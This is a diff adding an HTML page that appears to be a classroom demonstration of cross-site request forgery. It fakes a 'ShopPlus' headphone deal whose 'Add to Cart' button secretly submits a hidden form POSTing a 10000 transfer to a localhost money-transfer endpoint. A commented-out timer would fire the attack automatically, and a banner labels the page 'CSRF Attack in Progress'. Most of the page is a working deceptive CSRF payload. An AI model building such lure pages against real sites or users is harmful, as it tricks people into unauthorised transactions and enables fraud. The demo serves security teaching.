@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <title>ShopPlus - Exclusive Deals</title>
+    <style>
+      body {
+        font-family: Arial, sans-serif;
+        background-color: #f9f9f9;
+        margin: 0;
+        padding: 0;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+      }
+
+      .container {
+        background: white;
+        padding: 30px 40px;
+        border-radius: 10px;
+        box-shadow: 0 8px 16px rgba(0, 0, 0, 0.1);
+        text-align: center;
+        max-width: 400px;
+      }
+
+      img {
+        max-width: 100%;
+        border-radius: 8px;
+        margin-bottom: 20px;
+      }
+
+      h1 {
+        font-size: 20px;
+        color: #888;
+        margin-bottom: 10px;
+      }
+
+      .product-title {
+        font-size: 24px;
+        color: #333;
+        margin-bottom: 10px;
+      }
+
+      .price {
+        color: #009688;
+        font-size: 20px;
+        margin-bottom: 20px;
+      }
+
+      button {
+        padding: 12px 25px;
+        font-size: 16px;
+        background-color: #ff6f00;
+        color: white;
+        border: none;
+        border-radius: 6px;
+        cursor: pointer;
+        transition: background 0.2s;
+      }
+
+      button:hover {
+        background-color: #e65100;
+      }
+
+      .note {
+        margin-top: 30px;
+        color: #d32f2f;
+        font-size: 14px;
+        font-weight: bold;
+      }
+      .hint {
+        opacity: 0.3;
+        position: fixed;
+        top: 10px;
+        left: 50%;
+        transform: translateX(-50%);
+        font-size: 18px;
+        color: rgb(96, 8, 8);
+        animation: flicker 3s infinite ease-in-out;
+        pointer-events: none;
+        user-select: none;
+        text-shadow: 0 0 5px rgba(255, 0, 0, 0.5);
+      }
+
+      @keyframes flicker {
+        0%,
+        100% {
+          opacity: 0.1;
+          text-shadow: 0 0 3px rgba(255, 0, 0, 0.3);
+        }
+        25% {
+          opacity: 0.3;
+          text-shadow: 0 0 8px rgba(255, 0, 0, 0.6);
+        }
+        50% {
+          opacity: 0.2;
+          text-shadow: 0 0 12px rgba(255, 0, 0, 0.4);
+        }
+        75% {
+          opacity: 0.3;
+          text-shadow: 0 0 6px rgba(255, 0, 0, 0.7);
+        }
+      }
+    </style>
+  </head>
+
+  <body>
+    <h1 class="hint">😈 CSRF Attack in Progress...</h1>
+    <br />
+    <div class="container">
+      <!-- keep this for your demo -->
+      <img width="100" height="100" src="./headphone.png" alt="product" />
+      <div class="product-title">Wireless Headphones Pro</div>
+      <div class="price">Only $99.99</div>
+      <button onclick="attack()">Add to Cart</button>
+      <div class="note">Limited Stock Available!</div>
+    </div>
+
+    <!-- Hidden malicious form -->
+    <form
+      action="http://localhost:9000/transfer-money"
+      method="POST"
+      style="display: none"
+      id="csrfForm"
+    >
+      <input type="hidden" name="amount" value="10000" />
+      <button>transfer-money</button>
+    </form>
+
+    <script>
+      function attack() {
+        document.getElementById("csrfForm").submit();
+      }
+
+      /*  setTimeout(() => {
+        attack();
+      }, 2000); */
+    </script>
+  </body>
+</html>
